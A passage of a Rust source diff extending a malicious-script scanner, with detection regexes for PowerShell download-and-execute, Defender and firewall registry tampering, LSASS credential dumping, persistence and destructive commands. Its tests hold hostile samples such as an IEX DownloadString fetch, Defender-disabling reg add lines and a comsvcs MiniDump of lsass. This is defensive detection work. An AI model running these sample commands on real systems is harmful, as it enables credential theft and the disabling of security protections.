@@ -88,6 +88,12 @@ fn first_line(text: &str) -> &str {
     text.split('\n').next().unwrap_or(text)
 }
 
+fn line_around(text: &str, start: usize, end: usize) -> &str {
+    let line_start = text[..start].rfind('\n').map(|idx| idx + 1).unwrap_or(0);
+    let line_end = text[end..].find('\n').map(|idx| end + idx).unwrap_or(text.len());
+    &text[line_start..line_end]
+}
+
 // ---------------------------------------------------------------------------
 // 归一化 / Base64 / 文本识别
 // ---------------------------------------------------------------------------
@@ -108,7 +114,7 @@ fn merge_concat_fragments(text: &str) -> String {
         return text.to_string();
     }
     let mut current = text.to_string();
-    for _ in 0..3 {
+    for _ in 0..8 {
         let mut count = 0usize;
         let merged = RE_CONCAT_FRAG
             .replace_all(&current, |caps: &regex::Captures<'_>| {
@@ -143,6 +149,7 @@ fn normalize(low: &str, kind: &str, merge_concat: bool) -> String {
         out = out.replace('^', "");
     }
     if kind == "ps1" {
+        out = out.replace("`\r\n", " ").replace("`\n", " ");
         out = out.replace('`', "");
     }
     if merge_concat {
@@ -220,6 +227,21 @@ fn decode_utf16le(raw: &[u8]) -> String {
     String::from_utf16_lossy(&units)
 }
 
+fn decode_utf16be(raw: &[u8]) -> String {
+    let even = raw.len() & !1;
+    let units: Vec<u16> = raw[..even]
+        .chunks_exact(2)
+        .map(|pair| u16::from_be_bytes([pair[0], pair[1]]))
+        .collect();
+    String::from_utf16_lossy(&units)
+}
+
+fn utf16_ascii_score(text: &str) -> usize {
+    text.chars()
+        .filter(|ch| ch.is_ascii_graphic() || matches!(ch, ' ' | '\r' | '\n' | '\t'))
+        .count()
+}
+
 fn latin1(raw: &[u8]) -> String {
     raw.iter().map(|&byte| byte as char).collect()
 }
@@ -230,15 +252,29 @@ fn payload_text(blob: &str) -> String {
         return String::new();
     }
     let zeros = raw.iter().filter(|&&b| b == 0).count();
-    let text = if zeros as f64 / raw.len() as f64 > 0.10 {
-        decode_utf16le(&raw)
+    if zeros as f64 / raw.len() as f64 > 0.10 {
+        // 恶意载荷可能用 UTF-16BE，也可能用 PowerShell 标准的 UTF-16LE；
+        // 两种都试，按 ASCII 可读字符数选择，避免把 BE 解成 CJK 乱码后漏检。
+        let mut chosen = String::new();
+        let mut best = 0usize;
+        for candidate in [decode_utf16le(&raw), decode_utf16be(&raw)] {
+            if !text_likeness(&candidate) {
+                continue;
+            }
+            let score = utf16_ascii_score(&candidate);
+            if chosen.is_empty() || score > best {
+                chosen = candidate;
+                best = score;
+            }
+        }
+        chosen
     } else {
-        match std::str::from_utf8(&raw) {
+        let text = match std::str::from_utf8(&raw) {
             Ok(valid) => valid.to_string(),
             Err(_) => latin1(&raw),
-        }
-    };
-    if text_likeness(&text) { text } else { String::new() }
+        };
+        if text_likeness(&text) { text } else { String::new() }
+    }
 }
 
 fn has_script_payload_tokens(text: &str) -> bool {
@@ -261,6 +297,7 @@ fn has_script_payload_tokens(text: &str) -> bool {
             "execute(",
             "eval(",
             "regwrite",
+            "reg.write",
             "currentversion\\run",
             "schtasks",
             "certutil",
@@ -279,21 +316,28 @@ fn queue_decoded(decoded: &mut Vec<String>, payload: String) {
     decoded.push(payload);
 }
 
-fn first_base64_argument(text: &str, anchor: &str) -> String {
+fn base64_arguments(text: &str, anchor: &str) -> Vec<String> {
     // anchor 是 ASCII 关键词；在原文上用大小写不敏感正则定位，避免先 to_lowercase
-    // 后非 ASCII 字符改变字节偏移导致窗口错位。
+    // 后非 ASCII 字符改变字节偏移导致窗口错位。最多检查 4 处 anchor、收集 2 段。
     let pattern = format!("(?i){}", regex::escape(anchor));
     let Ok(anchor_re) = Regex::new(&pattern) else {
-        return String::new();
+        return Vec::new();
     };
-    let Some(m) = anchor_re.find(text) else {
-        return String::new();
-    };
-    let window = window_after(text, m.end(), 4096);
-    let Some(found) = RE_B64_ARG.find(window) else {
-        return String::new();
-    };
-    payload_text(found.as_str())
+    let mut payloads = Vec::new();
+    for (index, m) in anchor_re.find_iter(text).enumerate() {
+        if index >= 4 || payloads.len() >= 2 {
+            break;
+        }
+        let window = window_after(text, m.end(), 4096);
+        let Some(found) = RE_B64_ARG.find(window) else {
+            continue;
+        };
+        let payload = payload_text(found.as_str());
+        if !payload.is_empty() && !payloads.contains(&payload) {
+            payloads.push(payload);
+        }
+    }
+    payloads
 }
 
 // ---------------------------------------------------------------------------
@@ -479,10 +523,17 @@ re_static!(
     r"downloadstring|downloadfile|downloaddata|invoke-webrequest|invoke-restmethod|start-bitstransfer|net\.webclient|httpclient"
 );
 re_static!(
+    RE_PS_DOWNLOAD_ALIASES,
+    r"(?:^|[\s;|&(])(?:iwr|irm)(?:[\s;|&)]|$)"
+);
+re_static!(
     RE_ASSEMBLY_LOAD,
     r"\[reflection\.assembly\]::(?:load|loadfrom|loadwithpartialname)"
 );
-re_static!(RE_AMSI_TOKEN, r"amsi(?:context|session|scanbuffer|opensession)");
+re_static!(
+    RE_AMSI_TOKEN,
+    r"amsi(?:context|session|scanbuffer|opensession|initialize|uninitialize|notify|\.dll)"
+);
 re_static!(
     RE_AMSI_ACTION,
     r"\b(?:getfield|setvalue|bindingflags|nonpublic|virtualprotect|writeprocessmemory|getprocaddress|loadlibrary|dllimport|memorystream|reflection\.emit|marshal)\b"
@@ -498,7 +549,7 @@ re_static!(RE_MPPREFERENCE, r"(?:set|add)-mppreference\b");
 re_static!(RE_MP_EXCLUSION, r"-exclusion(?:path|process|extension|ipaddress)?\b");
 re_static!(
     RE_MP_DISABLE,
-    r"-disable(?:realtimemonitoring|behaviormonitoring|ioavprotection|scriptscanning|blockatfirstseen)\b"
+    r"-disable(?:realtimemonitoring|behaviormonitoring|ioavprotection|scriptscanning|blockatfirstseen|archivescanning|emailscanning|removabledrivescanning|scanningnetworkfiles)\b"
 );
 re_static!(
     RE_MP_STRONG,
@@ -512,10 +563,16 @@ re_static!(
     r"createthread|createremotethread|getdelegateforfunctionpointer|callwindowproc|queueuserapc|ntcreatethread"
 );
 re_static!(RE_MARSHAL_PTR, r"ptrtostring(?:bstr|ansi|auto)?|securestringtobstr");
-re_static!(
-    RE_ENCODED_CMD,
-    r#"(?i)(?:^|\s)-e(?:nc(?:odedcommand)?)?\s+["']?([A-Za-z0-9+/=]{40,})"#
-);
+const PS_ENCODED_SWITCH: &str = r"(?:-encodedcommand|-encodedcomman|-encodedcomma|-encodedcomm|-encodedcom|-encodedco|-encodedc|-encoded|-encode|-encod|-enco|-enc|-en|-ec|-e)";
+static RE_ENCODED_CMD: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(&format!(
+        r#"(?i)(?:^|\s){PS_ENCODED_SWITCH}\b\s+["']?([A-Za-z0-9+/=]{{40,}})"#
+    ))
+    .expect("encoded command regex")
+});
+static RE_ENCODED_SWITCH: LazyLock<Regex> = LazyLock::new(|| {
+    Regex::new(&format!(r"(?i)(?:^|\s){PS_ENCODED_SWITCH}\b")).expect("encoded switch regex")
+});
 re_static!(RE_WATCHDOG_LABEL, r"(?m)^\s*:([A-Za-z0-9_.-]{2,})");
 re_static!(RE_WATCHDOG_GOTO, r"\bgoto\s+([A-Za-z0-9_.-]+)");
 re_static!(
@@ -528,7 +585,7 @@ re_static!(RE_NET_START, r"\bnet\s+start\b");
 re_static!(RE_SCHTASKS_CREATE, r"/create\b");
 re_static!(
     RE_SCHTASKS_SYSTEM,
-    r#"/ru\s+["']?system\b|/rl\s+["']?highest\b|-user\s+["']?system\b|-runlevel\s+highest"#
+    r#"/ru\s+["']?(?:system|nt\s+authority\\+system)\b|/rl\s+["']?highest\b|-user\s+["']?(?:system|nt\s+authority\\+system)\b|-runlevel\s+highest"#
 );
 re_static!(RE_SCHTASKS_TR, r"/tr\s+");
 re_static!(
@@ -537,7 +594,7 @@ re_static!(
 );
 re_static!(
     RE_SCHEDULED_TEMP,
-    r#"(?:%temp%|%tmp%|%appdata%|%localappdata%|users\\+public|\\+appdata\\+|/tmp/)[^\s"']*\.(?:exe|dll|scr|ps1|vbs|js|hta|bat|cmd)\b"#
+    r#"(?:%temp%|%tmp%|%appdata%|%localappdata%|users\\+public|\\+appdata\\+|/tmp/|\$env:(?:temp|tmp|appdata|localappdata|programdata))[^\s"']*\.(?:exe|dll|scr|ps1|vbs|js|hta|bat|cmd)\b"#
 );
 re_static!(RE_HAS_HTA, r"\.hta\b");
 re_static!(
@@ -546,11 +603,14 @@ re_static!(
 );
 re_static!(
     RE_SCHEDULED_RISK,
-    r"(?:^|\s)-e(?:nc(?:odedcommand)?)?\b|(?:^|\s)-w(?:indowstyle)?\s+(?:hidden|h)\b|-nop(?:rofile)?\b|-executionpolicy\s+bypass\b|-ep\s+bypass\b|\biex\b|invoke-expression|downloadstring|downloadfile|frombase64"
+    r"(?:^|\s)-w(?:indowstyle)?\s+(?:hidden|h)\b|-nop(?:rofile)?\b|-executionpolicy\s+bypass\b|-ep\s+bypass\b|\biex\b|invoke-expression|downloadstring|downloadfile|frombase64"
 );
 re_static!(RE_SCHEDULED_REMOTE_TOOL, r"\b(?:mshta|regsvr32|certutil|bitsadmin)\b");
 re_static!(RE_REGISTER_TASK, r"register-scheduledtask\b");
-re_static!(RE_TASK_USER, r#"-(?:user|runlevel)\s+["']?(?:system|highest)"#);
+re_static!(
+    RE_TASK_USER,
+    r#"-(?:user|runlevel)\s+["']?(?:system|nt\s+authority\\+system|highest)"#
+);
 re_static!(RE_TASK_ACTION, r"(?:new-scheduledtaskaction|register-scheduledtask)\b");
 re_static!(RE_CERT_URL, r"-urlcache\b|-verifyctl\b");
 re_static!(RE_CERT_DECODE, r"-decode\b|-decodehex\b");
@@ -595,7 +655,7 @@ re_static!(
 re_static!(RE_RUN_KEY, r"currentversion\\+(?:run|runonce)\b");
 re_static!(
     RE_REG_WRITE,
-    r"\breg(?:\.exe)?\s+(?:add|delete)\b|regwrite|(?:set|new)-itemproperty"
+    r"\breg(?:\.exe)?\s+(?:add|delete)\b|reg\.?write\b|(?:set|new)-itemproperty"
 );
 re_static!(
     RE_RUN_KEY_SUSPICIOUS,
@@ -623,11 +683,11 @@ re_static!(RE_SC_CREATE, r"\bsc(?:\.exe)?\s+create\b|new-service\b");
 re_static!(RE_BINPATH, r"binpath|binarypathname");
 re_static!(
     RE_SERVICE_SUSPICIOUS,
-    r#"%temp%|%appdata%|users\\public|programdata|https?://|powershell|wscript|cmd\.exe|\.vbs\b|\.js\b|\.bat\b"#
+    r#"%temp%|%appdata%|users\\public|programdata|https?://|powershell|wscript|cmd\.exe|\.vbs\b|\.js\b|\.bat\b|\$env:(?:temp|tmp|appdata|localappdata|programdata|userprofile|public)"#
 );
 re_static!(
     RE_SHADOW_DELETE,
-    r"vssadmin\s+delete\s+shadows|wmic\s+shadowcopy\s+delete|win32_shadowcopy"
+    r"vssadmin(?:\.exe)?\s+delete\s+shadows|wmic(?:\.exe)?\s+shadowcopy\s+delete|win32_shadowcopy"
 );
 re_static!(
     RE_BCDEDIT_SABOTAGE,
@@ -639,7 +699,7 @@ re_static!(
 );
 re_static!(
     RE_DISK_FORMAT,
-    r"\bformat\s+[a-z]:|cipher\s+/w|wbadmin\s+delete\s+(?:catalog|series|systemstate)"
+    r"\bformat(?:\.com)?\s+[a-z]:|cipher(?:\.exe)?\s+/w|wbadmin(?:\.exe)?\s+delete\s+(?:catalog|series|systemstate)"
 );
 re_static!(RE_DELETE_CMD, r"\b(?:deletefolder|remove-item|rmdir|rd|del|erase)\b");
 re_static!(RE_SEGMENT_SPLIT, r"[;&|\r\n]");
@@ -656,16 +716,16 @@ re_static!(
 );
 re_static!(
     RE_ACCOUNT_ADD,
-    r#"\bnet\s+user\s+[^\s"']+\s+(?:[^\n]*\s)?/add\b|new-localuser\b"#
+    r#"\bnet(?:1)?(?:\.exe)?\s+user\s+[^\s"']+\s+(?:[^\n]*\s)?/add\b|new-localuser\b"#
 );
 re_static!(
     RE_ACCOUNT_PASSWORD,
-    r#"\bnet\s+user\s+[^\s"']+\s+[^\s"'/][^\s"']*"#
+    r#"\bnet(?:1)?(?:\.exe)?\s+user\s+[^\s"']+\s+[^\s"'/][^\s"']*"#
 );
-re_static!(RE_ACCOUNT_PASSWORD_FLAG, r#"\bnet\s+user\s+[^\s"']+\s+/"#);
+re_static!(RE_ACCOUNT_PASSWORD_FLAG, r#"\bnet(?:1)?(?:\.exe)?\s+user\s+[^\s"']+\s+/"#);
 re_static!(
     RE_LOCALGROUP_ADMIN,
-    r"\bnet\s+localgroup\s+(?:administrators?|administradores)\s+[^\n]*?/add\b"
+    r#"\bnet(?:1)?(?:\.exe)?\s+localgroup\s+(?:administrators?|administradores)\s+[^\n]*?/add\b|\badd-localgroupmember\b[^\n]{0,160}(?:administrators?|administradores|-sid\s+["']?s-1-5-32-544\b)"#
 );
 re_static!(RE_AV_STOP, r#"\breg(?:\.exe)?\s+delete\b|regdelete\b"#);
 re_static!(RE_AV_RUN_KEY, r"currentversion\\+run(?:once)?\b");
@@ -684,12 +744,16 @@ re_static!(
 );
 re_static!(
     RE_POLICY_WRITE,
-    r"reg(?:\.exe)?\s+add|regwrite|(?:set|new)-itemproperty"
+    r"reg(?:\.exe)?\s+add|reg\.?write\b|(?:set|new)-itemproperty"
 );
-re_static!(RE_WEVTUTIL_CLEAR, r"wevtutil\s+cl\b|clear-eventlog\b");
+re_static!(RE_WEVTUTIL_CLEAR, r"wevtutil(?:\.exe)?\s+cl\b|clear-eventlog\b");
 re_static!(
     RE_TASKKILL_CRITICAL,
     r#"taskkill[^\n]{0,80}/im\s+["']?(services|winlogon|svchost|csrss|lsass|smss|wininit)\.exe"#
+);
+re_static!(
+    RE_TASKKILL_CRITICAL_CORE,
+    r#"taskkill[^\n]{0,80}/im\s+["']?(winlogon|lsass|csrss|smss|wininit)\.exe"#
 );
 re_static!(RE_ATTR_HIDDEN, r"attrib\s+\+h\b|attributes\s*=.*\bor\s+2\b|setfileattr");
 re_static!(
@@ -734,7 +798,7 @@ re_static!(RE_MIRC_DCC, r"dcc\s+send|/dcc");
 re_static!(RE_AUTORUN_MARKER, r"\[autorun\]|shellexecute");
 re_static!(
     RE_ASSOC_PROGID,
-    r"(?:classes\\+|hkcr:(?:[\\/]+)?|hkcr\\+)(?:txtfile|hlpfile|regfile|chmfile|chm\.file|exefile|batfile|inifile)"
+    r"(?:classes\\+|hkcr:(?:[\\/]+)?|hkcr\\+|registry::hkey_classes_root\\+)(?:txtfile|hlpfile|regfile|chmfile|chm\.file|exefile|batfile|inifile|cmdfile|vbsfile|jsfile|jsefile|wsffile)"
 );
 re_static!(RE_ASSOC_COMMAND, r"shell\\+open\\+command");
 re_static!(
@@ -800,6 +864,54 @@ re_static!(RE_CREATEOBJECT_REPLACE, r"createobject\s*\(\s*replace\s*\(");
 re_static!(RE_HEX_BLOB, r"[0-9a-fA-F]{2000,}");
 re_static!(RE_CARET_ESCAPE, r"\^[a-z]");
 re_static!(RE_HEX_ESCAPE, r"\\x[0-9a-f]{2}");
+re_static!(
+    RE_EVAL_DECODE,
+    r"\b(?:eval|execute|executeglobal|settimeout|setinterval|new\s+function)\s*\(\s*(?:window\.)?(?:atob|unescape|decodeuricomponent)\s*\("
+);
+re_static!(
+    RE_DEFENDER_FEATURE,
+    r"disable(?:antispyware|antivirus|realtimemonitoring|behaviormonitoring|ioavprotection|scriptscanning|archivescanning|emailscanning|removabledrivescanning|blockatfirstseen)"
+);
+re_static!(RE_DEFENDER_ZERO_FEATURE, r"(?:spynetreporting|mapsreporting|tamperprotection)\b");
+re_static!(RE_DEFENDER_CONSENT, r"submitsamplesconsent\b");
+re_static!(RE_DEFENDER_EXCLUSION, r"windows defender\\+exclusions\b");
+re_static!(RE_ENABLE_FIREWALL, r"enablefirewall\b");
+re_static!(
+    RE_DEFENDER_REG_WRITE,
+    r"\breg(?:\.exe)?\s+add\b|reg\.?write\b|(?:set|new)-itemproperty\b"
+);
+re_static!(
+    RE_VALUE_ON,
+    r#"(?:/d\s+["']?(?:1|0x0*1)\b|-value\s+["']?\$?(?:true|1)\b|(?:=|,)\s*["']?(?:1|true|\$true)\b|dword:0*1\b)"#
+);
+re_static!(
+    RE_VALUE_ZERO,
+    r#"(?:/d\s+["']?(?:0|0x0+|disabled)\b|-value\s+["']?\$?(?:false|0|disabled)\b|(?:=|,)\s*["']?(?:0|false|\$false|disabled)\b|dword:0+\b)"#
+);
+re_static!(
+    RE_VALUE_CONSENT,
+    r#"(?:/d\s+["']?2\b|-value\s+["']?2\b|(?:=|,)\s*["']?2\b|dword:0*2\b)"#
+);
+re_static!(
+    RE_CRED_COMSVCS,
+    r"\bcomsvcs(?:\.dll)?\b[^\n]{0,80}\bminidump\b"
+);
+re_static!(
+    RE_CRED_PROCDUMP,
+    r"\bprocdump(?:64)?(?:\.exe)?\b[^\n]{0,120}\blsass(?:\.exe)?\b"
+);
+re_static!(
+    RE_CRED_REG_SAVE,
+    r"\breg(?:\.exe)?\s+save\s+(?:hklm\\+)?(?:sam|system|security)\b"
+);
+re_static!(
+    RE_CRED_NTDSUTIL,
+    r"\bntdsutil(?:\.exe)?\b[\s\S]{0,160}\b(?:ac\s+i\s+ntds|ifm)\b"
+);
+re_static!(
+    RE_CRED_MIMIKATZ,
+    r"\b(?:mimikatz|sekurlsa|invoke-mimikatz)\b"
+);
 
 const AV_SERVICES: &str = "windefend|windows defender|sense|securityhealthservice|wdnissvc|wuauserv|sharedaccess|mpssvc|mcafee|mcshield|avast|avastsvc|avgsvc|avp|kaspersky|ekrn|eset|nod32|symantec|ccsvchst|avguard|360rp|360sd|360safe|360tray|zhudongfangyu|qqpcmgr";
 const AV_PROCESSES: &str = "msmpeng|msascui|avp|ekrn|ccsvchst|avguard|360tray|qqpcmgr|zhudongfangyu|avastsvc|avgsvc|mcshield";
@@ -826,7 +938,7 @@ fn scheduled_payload_suspicious(window: &str) -> bool {
     if !RE_SCHEDULED_TARGET.is_match(window) {
         return false;
     }
-    if RE_SCHEDULED_RISK.is_match(window) {
+    if RE_SCHEDULED_RISK.is_match(window) || RE_ENCODED_SWITCH.is_match(window) {
         return true;
     }
     RE_SCHEDULED_REMOTE_TOOL.is_match(window) && window.contains("http")
@@ -930,6 +1042,72 @@ fn mppreference_disables(window: &str) -> bool {
     false
 }
 
+fn defender_registry_tamper(low: &str) -> bool {
+    if !low.contains("windows defender") || !RE_DEFENDER_REG_WRITE.is_match(low) {
+        return false;
+    }
+    for m in RE_DEFENDER_EXCLUSION.find_iter(low) {
+        if RE_DEFENDER_REG_WRITE.is_match(line_around(low, m.start(), m.end())) {
+            return true;
+        }
+    }
+    for m in RE_DEFENDER_FEATURE.find_iter(low) {
+        let line = line_around(low, m.start(), m.end());
+        if RE_DEFENDER_REG_WRITE.is_match(line) && RE_VALUE_ON.is_match(line) {
+            return true;
+        }
+    }
+    for m in RE_DEFENDER_ZERO_FEATURE.find_iter(low) {
+        let line = line_around(low, m.start(), m.end());
+        if RE_DEFENDER_REG_WRITE.is_match(line) && RE_VALUE_ZERO.is_match(line) {
+            return true;
+        }
+    }
+    for m in RE_DEFENDER_CONSENT.find_iter(low) {
+        let line = line_around(low, m.start(), m.end());
+        if RE_DEFENDER_REG_WRITE.is_match(line) && RE_VALUE_CONSENT.is_match(line) {
+            return true;
+        }
+    }
+    false
+}
+
+fn firewall_registry_disable(low: &str) -> bool {
+    if !low.contains("enablefirewall") || !RE_POLICY_WRITE.is_match(low) {
+        return false;
+    }
+    for m in RE_ENABLE_FIREWALL.find_iter(low) {
+        let line = line_around(low, m.start(), m.end());
+        if RE_POLICY_WRITE.is_match(line) && RE_VALUE_ZERO.is_match(line) {
+            return true;
+        }
+    }
+    false
+}
+
+fn collect_credentials(ctx: &Ctx) -> Vec<Hit> {
+    let low = ctx.compact.as_str();
+    if !(low.contains("lsass")
+        || low.contains("comsvcs")
+        || low.contains("procdump")
+        || low.contains("mimikatz")
+        || low.contains("sekurlsa")
+        || low.contains("ntdsutil")
+        || (low.contains("reg") && low.contains("save")))
+    {
+        return Vec::new();
+    }
+    if RE_CRED_COMSVCS.is_match(low)
+        || RE_CRED_PROCDUMP.is_match(low)
+        || RE_CRED_REG_SAVE.is_match(low)
+        || RE_CRED_NTDSUTIL.is_match(low)
+        || RE_CRED_MIMIKATZ.is_match(low)
+    {
+        return vec![hit("credential_dump")];
+    }
+    Vec::new()
+}
+
 fn collect_powershell(ctx: &mut Ctx) -> Vec<Hit> {
     let mut hits = Vec::new();
     let low = ctx.compact.as_str();
@@ -938,7 +1116,8 @@ fn collect_powershell(ctx: &mut Ctx) -> Vec<Hit> {
     } else {
         None
     };
-    if RE_PS_DOWNLOAD_TOKENS.is_match(low) && url.is_some() {
+    let has_download = RE_PS_DOWNLOAD_TOKENS.is_match(low) || RE_PS_DOWNLOAD_ALIASES.is_match(low);
+    if has_download && url.is_some() {
         hits.push(hit_detail(
             "ps_download",
             take_chars(url.as_deref().unwrap_or(""), 60),
@@ -957,11 +1136,17 @@ fn collect_powershell(ctx: &mut Ctx) -> Vec<Hit> {
     {
         hits.push(hit("ps_hidden"));
     }
+    let needs_merged = low.contains("frombase64string") || low.contains("-e");
+    let merged = if needs_merged {
+        merge_concat_fragments(&ctx.text)
+    } else {
+        String::new()
+    };
     if low.contains("frombase64string") {
         hits.push(hit("ps_frombase64"));
-        let merged = merge_concat_fragments(&ctx.text);
-        let decoded = first_base64_argument(&merged, "frombase64string");
-        queue_decoded(&mut ctx.decoded_texts, decoded);
+        for payload in base64_arguments(&merged, "frombase64string") {
+            queue_decoded(&mut ctx.decoded_texts, payload);
+        }
     }
     if low.contains("reflection.assembly") && RE_ASSEMBLY_LOAD.is_match(low) {
         hits.push(hit("ps_assembly_load"));
@@ -992,7 +1177,7 @@ fn collect_powershell(ctx: &mut Ctx) -> Vec<Hit> {
     }
     if low.contains("add-type") {
         hits.push(hit("ps_add_type"));
-        if url.is_some() && RE_PS_DOWNLOAD_TOKENS.is_match(low) {
+        if url.is_some() && has_download {
             hits.push(hit_detail(
                 "ps_inline_csharp_download",
                 take_chars(url.as_deref().unwrap_or(""), 60),
@@ -1008,15 +1193,25 @@ fn collect_powershell(ctx: &mut Ctx) -> Vec<Hit> {
             hits.push(hit("ps_marshal_shellcode"));
         }
     }
+    // -EncodedCommand：接受 PowerShell 实际支持的全部前缀简写（-e/-en/-ec/-enc/
+    // -encoded...）；合并拼接片段后逐条解码（最多 4 条、排队 2 段），避免第一条
+    // 是良性编码命令时漏掉后面的恶意命令。
     if low.contains("-e") {
-        let merged = merge_concat_fragments(&ctx.text);
-        if let Some(caps) = RE_ENCODED_CMD.captures(&merged) {
-            if let Some(blob) = caps.get(1) {
+        let mut seen = 0usize;
+        for caps in RE_ENCODED_CMD.captures_iter(&merged) {
+            let Some(blob) = caps.get(1) else {
+                continue;
+            };
+            if seen == 0 {
                 hits.push(hit_detail(
                     "ps_encoded_command",
                     format!("{} 字符", blob.as_str().chars().count()),
                 ));
-                queue_decoded(&mut ctx.decoded_texts, payload_text(blob.as_str()));
+            }
+            queue_decoded(&mut ctx.decoded_texts, payload_text(blob.as_str()));
+            seen += 1;
+            if seen >= 4 {
+                break;
             }
         }
     }
@@ -1143,9 +1338,7 @@ fn collect_persistence(ctx: &Ctx) -> Vec<Hit> {
             let _ = startup;
         }
     }
-    if (low.contains("sc create") || low.contains("new-service"))
-        && (low.contains("binpath") || low.contains("binarypathname"))
-        && RE_SC_CREATE.is_match(low)
+    if RE_SC_CREATE.is_match(low)
         && RE_BINPATH.is_match(low)
         && RE_SERVICE_SUSPICIOUS.is_match(low)
     {
@@ -1154,6 +1347,8 @@ fn collect_persistence(ctx: &Ctx) -> Vec<Hit> {
     if low.contains("register-wmievent")
         || low.contains("__eventfilter")
         || low.contains("commandlineeventconsumer")
+        || low.contains("activescripteventconsumer")
+        || low.contains("__filtertoconsumerbinding")
     {
         hits.push(hit("persist_wmi_event"));
     }
@@ -1173,8 +1368,9 @@ fn collect_destructive(ctx: &Ctx) -> Vec<Hit> {
         hits.push(hit("destroy_boot_config"));
     }
     if low.contains("format ")
+        || low.contains("format.com")
         || low.contains("diskpart")
-        || low.contains("cipher /w")
+        || low.contains("cipher")
         || low.contains("wbadmin")
     {
         let diskpart_clean = low.contains("diskpart") && RE_DISKPART_CLEAN.is_match(low);
@@ -1219,7 +1415,7 @@ fn collect_destructive(ctx: &Ctx) -> Vec<Hit> {
             hits.push(hit("destroy_mass_delete"));
         }
     }
-    if low.contains("net user") || low.contains("new-localuser") {
+    if low.contains("user") {
         if RE_ACCOUNT_ADD.is_match(low) {
             hits.push(hit("account_add"));
         }
@@ -1227,7 +1423,9 @@ fn collect_destructive(ctx: &Ctx) -> Vec<Hit> {
             hits.push(hit("account_password_set"));
         }
     }
-    if low.contains("net localgroup") && RE_LOCALGROUP_ADMIN.is_match(low) {
+    if (low.contains("localgroup") || low.contains("add-localgroupmember"))
+        && RE_LOCALGROUP_ADMIN.is_match(low)
+    {
         hits.push(hit("account_privilege_add"));
     }
     hits
@@ -1254,6 +1452,12 @@ fn collect_defense_evasion(ctx: &Ctx) -> Vec<Hit> {
     }
     if low.contains("set-netfirewallprofile") && RE_NETFW_FALSE.is_match(low) {
         hits.push(hit("defense_firewall_disable"));
+    }
+    if firewall_registry_disable(low) {
+        hits.push(hit("defense_firewall_disable"));
+    }
+    if defender_registry_tamper(low) {
+        hits.push(hit("defense_defender_registry"));
     }
     if contains_any(
         low,
@@ -1283,7 +1487,18 @@ fn collect_defense_evasion(ctx: &Ctx) -> Vec<Hit> {
             .collect();
         critical.sort_unstable();
         critical.dedup();
-        if critical.len() >= 2 {
+        let mut core: Vec<&str> = RE_TASKKILL_CRITICAL_CORE
+            .captures_iter(low)
+            .filter_map(|caps| caps.get(1).map(|m| m.as_str()))
+            .collect();
+        core.sort_unstable();
+        core.dedup();
+        if !core.is_empty() {
+            hits.push(hit_detail(
+                "defense_process_kill_critical",
+                format!("{} 个核心系统进程", core.len()),
+            ));
+        } else if critical.len() >= 2 {
             hits.push(hit_detail(
                 "defense_process_kill_critical",
                 format!("{} 个系统进程", critical.len()),
@@ -1353,7 +1568,10 @@ fn collect_worm(ctx: &Ctx) -> Vec<Hit> {
     if low.contains("autorun.inf") && RE_AUTORUN_MARKER.is_match(low) {
         hits.push(hit("worm_autorun_inf"));
     }
-    if (low.contains("classes\\") || low.contains("shell\\open") || low.contains("hkcr"))
+    if (low.contains("classes\\")
+        || low.contains("shell\\open")
+        || low.contains("hkcr")
+        || low.contains("hkey_classes_root"))
         && RE_ASSOC_PROGID.is_match(low)
         && RE_ASSOC_COMMAND.is_match(low)
         && RE_REG_WRITE.is_match(low)
@@ -1596,6 +1814,9 @@ fn collect_obfuscation(ctx: &mut Ctx) -> Vec<Hit> {
     if dynamic_exec && constructed {
         hits.push(hit("obf_dynamic_exec"));
     }
+    if RE_EVAL_DECODE.is_match(&ctx.rule) {
+        hits.push(hit("obf_eval_decode"));
+    }
     let total_blob_len: usize = blobs.iter().map(String::len).sum();
     if dynamic_exec && !blobs.is_empty() && total_blob_len >= 10000 {
         hits.push(hit_detail(
@@ -1669,6 +1890,7 @@ fn collect_signals(ctx: &mut Ctx) -> Vec<Hit> {
         cols.push(collect_downloaders(ctx));
         cols.push(collect_persistence(ctx));
         cols.push(collect_destructive(ctx));
+        cols.push(collect_credentials(ctx));
         cols.push(collect_defense_evasion(ctx));
         cols.push(collect_worm(ctx));
         cols.push(collect_vbs(ctx));
@@ -1819,5 +2041,52 @@ mod tests {
     fn benign_vbs_log_writer_is_not_worm_infection() {
         let script = "Set fso = CreateObject(\"Scripting.FileSystemObject\")\r\nSet f = fso.OpenTextFile(\"C:\\logs\\app.log\", 2, True)\r\nf.WriteLine \"start\"\r\n";
         assert!(!ids(script, "vbs").contains(&"worm_file_infection".to_string()));
+    }
+
+    #[test]
+    fn decodes_utf16be_base64_payload() {
+        let payload = "IEX (New-Object Net.WebClient).DownloadString('http://x.invalid/a')";
+        let mut bytes = Vec::new();
+        for unit in payload.encode_utf16() {
+            bytes.extend_from_slice(&unit.to_be_bytes());
+        }
+        let b64 = B64.encode(bytes);
+        let script = format!("[Convert]::FromBase64String('{b64}')\n");
+        let found = ids(&script, "ps1");
+        assert!(found.contains(&"ps_frombase64".to_string()));
+        assert!(found.contains(&"ps_iex".to_string()));
+        assert!(found.contains(&"ps_download".to_string()));
+    }
+
+    #[test]
+    fn defender_registry_is_line_scoped_and_joins_ps_continuation() {
+        let cross = "@echo off\r\nreg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\" /v DisableAntiSpyware /t REG_DWORD /d 0 /f\r\nreg add \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\" /v Upd /t REG_DWORD /d 1 /f\r\n";
+        assert!(!ids(cross, "bat").contains(&"defense_defender_registry".to_string()));
+        let continuation = "Set-ItemProperty -Path 'HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows Defender' `\n  -Name DisableAntiSpyware `\n  -Value $true\n";
+        assert!(ids(continuation, "ps1").contains(&"defense_defender_registry".to_string()));
+        let zero = "Set-ItemProperty -Path 'HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows Defender' -Name DisableAntiSpyware -Value $false\n";
+        assert!(!ids(zero, "ps1").contains(&"defense_defender_registry".to_string()));
+    }
+
+    #[test]
+    fn credential_and_firewall_registry_rules_with_benign_negatives() {
+        assert!(ids("rundll32 comsvcs.dll, MiniDump 123 lsass.dmp full", "bat")
+            .contains(&"credential_dump".to_string()));
+        assert!(!ids("procdump.exe -ma notepad.exe notepad.dmp", "bat")
+            .contains(&"credential_dump".to_string()));
+        assert!(!ids("reg save HKLM\\Software C:\\sw.hiv", "bat")
+            .contains(&"credential_dump".to_string()));
